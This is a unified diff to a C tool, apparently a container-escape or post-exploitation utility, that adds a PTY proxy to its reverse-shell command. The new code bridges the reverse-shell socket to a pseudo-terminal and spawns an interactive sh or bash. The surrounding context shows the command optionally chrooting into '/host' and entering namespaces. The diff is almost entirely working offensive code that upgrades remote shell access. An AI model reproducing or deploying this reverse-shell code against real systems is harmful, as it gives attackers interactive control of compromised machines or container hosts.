@@ -14,7 +14,9 @@
 #include <stdio.h>
 #include <stdlib.h>
 #include <string.h>
+#include <sys/ioctl.h>
 #include <sys/mount.h>
+#include <sys/select.h>
 #include <sys/socket.h>
 #include <sys/stat.h>
 #include <sys/statfs.h>
@@ -23,6 +25,7 @@
 #include <sys/un.h>
 #include <sys/utsname.h>
 #include <sys/wait.h>
+#include <termios.h>
 #include <time.h>
 #include <unistd.h>
 
@@ -975,6 +978,93 @@ static int try_setns_file(const char *path, int nstype)
     return rc;
 }
 
+static void reap_child(pid_t pid)
+{
+    for (int i = 0; i < 20; i++) {
+        int st = 0;
+        pid_t r = waitpid(pid, &st, WNOHANG);
+        if (r == pid || r < 0) return;
+        usleep(10000);
+    }
+    kill(pid, SIGKILL);
+    waitpid(pid, NULL, 0);
+}
+
+/* Bridge the reverse-shell socket to a real PTY so the remote shell gets
+ * line editing, echo, job control and Ctrl-C. Returns 0 if handled. */
+static int run_pty_proxy(int sock)
+{
+    int master = posix_openpt(O_RDWR | O_NOCTTY);
+    if (master < 0) return -1;
+    if (grantpt(master) < 0 || unlockpt(master) < 0) {
+        close(master);
+        return -1;
+    }
+    char *slave_name = ptsname(master);
+    if (!slave_name) {
+        close(master);
+        return -1;
+    }
+    int slave = open(slave_name, O_RDWR | O_NOCTTY);
+    if (slave < 0) {
+        close(master);
+        return -1;
+    }
+    struct winsize ws;
+    memset(&ws, 0, sizeof(ws));
+    ws.ws_row = 40;
+    ws.ws_col = 120;
+    (void)ioctl(master, TIOCSWINSZ, &ws);
+
+    pid_t pid = fork();
+    if (pid < 0) {
+        close(master);
+        close(slave);
+        return -1;
+    }
+    if (pid == 0) {
+        close(master);
+        (void)setsid();
+        (void)ioctl(slave, TIOCSCTTY, 0);
+        dup2(slave, 0);
+        dup2(slave, 1);
+        dup2(slave, 2);
+        if (slave > 2) close(slave);
+        execl("/bin/sh", "sh", "-i", (char *)NULL);
+        execl("/bin/bash", "bash", "-i", (char *)NULL);
+        _exit(127);
+    }
+    close(slave);
+
+    char buf[8192];
+    for (;;) {
+        fd_set rfds;
+        FD_ZERO(&rfds);
+        FD_SET(sock, &rfds);
+        FD_SET(master, &rfds);
+        int maxfd = sock > master ? sock : master;
+        int n = select(maxfd + 1, &rfds, NULL, NULL, NULL);
+        if (n < 0) {
+            if (errno == EINTR) continue;
+            break;
+        }
+        if (FD_ISSET(sock, &rfds)) {
+            ssize_t r = read(sock, buf, sizeof(buf));
+            if (r <= 0) break;
+            if (write_all_fd(master, buf, (size_t)r) < 0) break;
+        }
+        if (FD_ISSET(master, &rfds)) {
+            ssize_t r = read(master, buf, sizeof(buf));
+            if (r <= 0) break;
+            if (write_all_fd(sock, buf, (size_t)r) < 0) break;
+        }
+    }
+    close(master);
+    kill(pid, SIGHUP);
+    reap_child(pid);
+    return 0;
+}
+
 static int cmd_revshell(int argc, char **argv)
 {
     int host_shell = 0;
@@ -1004,6 +1094,9 @@ static int cmd_revshell(int argc, char **argv)
             (void)chroot("/host");
         (void)chdir("/");
     }
+    signal(SIGPIPE, SIG_IGN);
+    if (run_pty_proxy(fd) == 0)
+        return 0;
     dup2(fd, 0);
     dup2(fd, 1);
     dup2(fd, 2);
